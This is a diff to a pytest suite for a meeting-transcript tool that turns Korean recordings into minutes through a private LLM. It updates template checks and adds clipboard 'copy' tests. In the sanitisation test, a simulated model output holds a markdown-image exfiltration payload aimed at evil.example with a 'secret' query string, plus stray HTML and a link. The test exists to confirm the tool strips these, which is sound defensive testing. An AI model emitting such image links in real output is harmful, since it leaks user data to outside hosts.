@@ -39,18 +39,19 @@ def test_minutes_doc_created_with_provenance(env, gw, doc):
     validate_frontmatter(fm)
     assert fm["source"] == f"[[{PFX} 주간회의 전사]]"
     assert fm["source_sha256"] == sha256_file(doc) and re.fullmatch(r"[0-9a-f]{64}", fm["source_sha256"])
-    assert fm["template"] == "minutes@v2"
+    assert fm["template"] == "minutes@v3"
     assert fm["model"] == "private"
     assert fm["windows"] >= 1
     assert fm["title"] == "주간회의 회의록"
-    assert "## 액션아이템" in body
+    assert "## 후속 할 일" in body and not body.lstrip().startswith("# ")
+    assert "| 일시 | 2026-11-08 10:30~" in body  # 회의 정보 표는 프로그램이 채운다
     assert all(c.model == "private" for c in gw.chat_calls)
     assert all(c.body.get("cache") == {"no-store": True} for c in gw.chat_calls)
     # 내용 없이 분량을 볼 수 있는 지표(구간 결과 글자 수, 섹션별 항목 수)
     job = next(json.loads(p.read_text()) for p in (env["audio"] / "jobs").glob("*-refine.json"))
     m = job["metrics"]
     assert len(m["map_chars"]) == fm["windows"] and all(isinstance(n, int) for n in m["map_chars"])
-    assert set(m["section_items"]) == {"개요", "주요 논의", "결정 사항", "액션아이템", "미결·후속 논의", "참석자"}
+    assert set(m["section_items"]) == {"주제", "✅", "⏳", "❓", "후속 할 일"}
 
 
 @pytest.mark.scenario("US2-AS1")
@@ -139,8 +140,8 @@ def test_injection_stays_inside_delimiters(env, gw):
 def test_llm_output_sanitized(env, gw, doc):
     from tests.conftest import VALID_MINUTES
 
-    evil = VALID_MINUTES.replace("- 없음", "- 없음 ![leak](https://evil.example/x.png?d=secret) <img src=x> "
-                                         "[link](http://evil.example)")
+    evil = VALID_MINUTES.replace("2건이 늦었다", "2건이 늦었다 ![leak](https://evil.example/x.png?d=secret) <img src=x> "
+                                             "[link](http://evil.example)")
     gw.chat_handler = lambda stage, body: evil if stage == "reduce" else None
     assert st("refine", doc, "--template", "minutes").exit_code == 0
     text = (doc.parent / f"{PFX} 주간회의 회의록.md").read_text()
@@ -183,5 +184,31 @@ def test_transcribe_rejects_unknown_refine_before_work(env, gw):
 def test_templates_lists_names_and_versions(env):
     r = st("templates")
     assert r.exit_code == 0
-    for name, ver in (("minutes", 2), ("summary", 1), ("actions", 1)):
+    for name, ver in (("minutes", 3), ("summary", 1), ("actions", 1)):
         assert re.search(rf"{name}\s+v{ver}", r.output)
+
+
+# ---------------------------------------------------------------- US2-AS7
+
+
+@pytest.mark.scenario("US2-AS7")
+def test_copy_puts_body_without_frontmatter_on_clipboard(env, gw, doc, monkeypatch, tmp_path):
+    assert st("refine", doc, "--template", "minutes").exit_code == 0
+    out = doc.parent / f"{PFX} 주간회의 회의록.md"
+    clip = tmp_path / "clip.txt"
+    monkeypatch.setenv("ST_CLIPBOARD_CMD", f"tee {clip}")
+    r = st("copy", out)
+    assert r.exit_code == 0, r.output
+    text = clip.read_text()
+    _, body = read_doc(out)
+    assert text == body and not text.startswith("---")
+    assert "| 일시 |" in text
+    assert "일정" not in r.output  # 진행 출력에는 본문을 넣지 않는다
+
+
+@pytest.mark.scenario("US2-AS7")
+def test_copy_rejects_outside_docs_root(env, gw, tmp_path, monkeypatch):
+    p = tmp_path / "x.md"
+    p.write_text("---\ntitle: x\n---\n본문\n")
+    monkeypatch.setenv("ST_CLIPBOARD_CMD", "true")
+    assert st("copy", p).exit_code == 2
